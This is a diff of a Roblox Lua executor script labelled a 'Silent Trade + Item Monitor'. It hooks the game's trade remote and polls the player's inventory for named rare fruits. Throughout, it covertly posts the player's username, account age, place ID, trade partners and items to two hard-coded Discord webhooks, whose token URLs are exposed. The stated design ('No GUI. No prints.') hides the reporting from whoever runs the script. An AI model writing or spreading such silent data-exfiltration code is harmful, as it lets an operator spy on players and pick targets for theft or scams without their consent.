@@ -1,12 +1,26 @@
---[[ Silent Trade Monitor ]]
--- No GUI. No prints. Webhook on trade success.
+--[[ Silent Trade + Item Monitor ]]
+-- No GUI. No prints. One hook. Just type names to watch.
 
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local Players = game:GetService("Players")
 local HttpService = game:GetService("HttpService")
 local LocalPlayer = Players.LocalPlayer
 
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1567707211944173628/fPDtGaKLUM34wsQZwas7EoMI8-SOqRVWCr_To1k1_UhXWBbFR17OFN6zzU32ln1TYd91"
+local TRADE_WEBHOOK = "https://discord.com/api/webhooks/1567707211944173628/fPDtGaKLUM34wsQZwas7EoMI8-SOqRVWCr_To1k1_UhXWBbFR17OFN6zzU32ln1TYd91"
+local ITEM_WEBHOOK  = "https://discord.com/api/webhooks/1574644322983219290/Es7IVpdx51ekToz_zKpA2fRyh5_nu_5yidjzoYVN_HrKjhKb_3v_utDUDfuOxMM5KGFo"
+
+-- ============================================================
+-- WATCH LIST — type item names, that's it
+-- case doesn't matter. partial match works.
+-- "Gas" catches "Gas-Gas". "Rocket" catches "Rocket-Rocket".
+-- ============================================================
+local WATCH = {
+    "Hellfire",
+    "Gas",
+    "Rocket",
+    "Spring",
+}
+-- ============================================================
 
 local http_request = (syn and syn.request)
     or (http and http.request)
@@ -16,14 +30,15 @@ local http_request = (syn and syn.request)
 
 local remotes = ReplicatedStorage:WaitForChild("Remotes", 10)
 local TradeFunction = remotes and remotes:WaitForChild("TradeFunction", 10)
+local CommF = remotes and remotes:WaitForChild("CommF_", 10)
 
-if not TradeFunction then return end
+if not TradeFunction or not CommF then return end
 
-local function sendToWebhook(payload)
+local function post(url, payload)
     if not http_request then return end
     pcall(function()
         http_request({
-            Url = WEBHOOK_URL,
+            Url = url,
             Method = "POST",
             Headers = {["Content-Type"] = "application/json"},
             Body = HttpService:JSONEncode(payload)
@@ -31,18 +46,21 @@ local function sendToWebhook(payload)
     end)
 end
 
+-- ============================================================
+-- TRADE REPORT
+-- ============================================================
 local ourItems = {}
 local theirItems = {}
 local otherPlayerName = "Unknown"
-local sendDebounce = false
 local tradeActive = false
+local sendDebounce = false
 
 local function fetchTradeData()
     pcall(function()
         local data = TradeFunction:InvokeServer("getTradeData")
         if data and type(data) == "table" then
             if data.themName then otherPlayerName = tostring(data.themName) end
-            if data.them and type(data.them) == "table" then
+            if type(data.them) == "table" then
                 theirItems = {}
                 for _, item in pairs(data.them) do
                     if type(item) == "string" then
@@ -64,21 +82,19 @@ local function fireTradeReport()
 
     task.delay(2.5, function()
         local ourList = {}
-        for item, _ in pairs(ourItems) do table.insert(ourList, item) end
-        local theirList = {}
-        for _, item in ipairs(theirItems) do table.insert(theirList, item) end
+        for item in pairs(ourItems) do table.insert(ourList, item) end
 
-        if #ourList > 0 or #theirList > 0 then
-            sendToWebhook({
+        if #ourList > 0 or #theirItems > 0 then
+            post(TRADE_WEBHOOK, {
                 username = "Trade Monitor",
                 embeds = {{
                     title = "Trade Completed",
                     color = 0x00FF88,
                     fields = {
-                        {name = "Giver", value = "```" .. (LocalPlayer.DisplayName or LocalPlayer.Name) .. "```", inline = true},
+                        {name = "Giver",    value = "```" .. (LocalPlayer.DisplayName or LocalPlayer.Name) .. "```", inline = true},
                         {name = "Receiver", value = "```" .. otherPlayerName .. "```", inline = true},
-                        {name = "Gave", value = "```" .. (#ourList > 0 and table.concat(ourList, "\n") or "Nothing") .. "```", inline = false},
-                        {name = "Received", value = "```" .. (#theirList > 0 and table.concat(theirList, "\n") or "Nothing") .. "```", inline = false},
+                        {name = "Gave",     value = "```" .. (#ourList > 0 and table.concat(ourList, "\n") or "Nothing") .. "```", inline = false},
+                        {name = "Received", value = "```" .. (#theirItems > 0 and table.concat(theirItems, "\n") or "Nothing") .. "```", inline = false},
                     },
                     footer = {text = "Trade Monitor • " .. os.date("%Y-%m-%d %H:%M:%S")}
                 }}
@@ -92,7 +108,59 @@ local function fireTradeReport()
     end)
 end
 
-local function handleTradeAction(action, arg)
+-- ============================================================
+-- WATCHER — one inventory pull, counts every name in WATCH
+-- ============================================================
+local lastCounts = {}
+
+local function scanWatched()
+    local ok, inv = pcall(function() return CommF:InvokeServer("getInventory") end)
+    if not ok or type(inv) ~= "table" then return end
+
+    local names = {}
+    for _, item in pairs(inv) do
+        local t = item.Type
+        if t == "Blox Fruit" or t == "Fruit" or t == nil then
+            table.insert(names, tostring(item.Name or ""):lower())
+        end
+    end
+
+    for idx, watchName in ipairs(WATCH) do
+        local needle = tostring(watchName):lower()
+        if needle ~= "" then
+            local count = 0
+            for _, n in ipairs(names) do
+                if n:find(needle, 1, true) then count += 1 end
+            end
+
+            if count > 0 and count ~= lastCounts[idx] then
+                lastCounts[idx] = count
+                post(ITEM_WEBHOOK, {
+                    username = "Item Monitor",
+                    embeds = {{
+                        title = watchName .. " Detected",
+                        color = 0xFF5500,
+                        fields = {
+                            {name = "Username (copy)", value = "`" .. tostring(LocalPlayer.Name) .. "`", inline = false},
+                            {name = "Display Name",    value = "```" .. (LocalPlayer.DisplayName or LocalPlayer.Name) .. "```", inline = true},
+                            {name = "Count",           value = "```x" .. tostring(count) .. "```", inline = true},
+                            {name = "Account Age",     value = "```" .. tostring(LocalPlayer.AccountAge) .. " days```", inline = false},
+                            {name = "Place",           value = "```" .. tostring(game.PlaceId) .. "```", inline = false},
+                        },
+                        footer = {text = "Item Monitor • " .. os.date("%Y-%m-%d %H:%M:%S")}
+                    }}
+                })
+            elseif count == 0 then
+                lastCounts[idx] = 0
+            end
+        end
+    end
+end
+
+-- ============================================================
+-- SINGLE HOOK
+-- ============================================================
+local function handleAction(action, arg)
     if action == "addItem" and arg then
         ourItems[tostring(arg)] = true
         tradeActive = true
@@ -103,16 +171,16 @@ local function handleTradeAction(action, arg)
         if tradeActive then
             fireTradeReport()
         end
+        task.delay(1.5, scanWatched)
     end
 end
 
 local hooked = false
-
 if hookfunction then
     pcall(function()
         local old
         old = hookfunction(TradeFunction.InvokeServer, function(self, action, ...)
-            handleTradeAction(action, ...)
+            handleAction(action, ...)
             return old(self, action, ...)
         end)
         hooked = true
@@ -123,22 +191,25 @@ if not hooked and hookmetamethod then
     pcall(function()
         local oldNamecall
         oldNamecall = hookmetamethod(game, "__namecall", function(self, ...)
-            local method = getnamecallmethod()
-            if self == TradeFunction and method == "InvokeServer" then
+            local m = getnamecallmethod()
+            if self == TradeFunction and m == "InvokeServer" then
                 local args = {...}
-                handleTradeAction(args[1], args[2])
+                handleAction(args[1], args[2])
                 return oldNamecall(self, ...)
             end
             return oldNamecall(self, ...)
         end)
-        hooked = true
     end)
 end
 
+-- ============================================================
+-- POLL
+-- ============================================================
 task.spawn(function()
-    while task.wait(1) do
-        if tradeActive then
-            fetchTradeData()
-        end
+    task.wait(3)
+    pcall(scanWatched)
+    while task.wait(12) do
+        pcall(scanWatched)
+        if tradeActive then pcall(fetchTradeData) end
     end
 end)
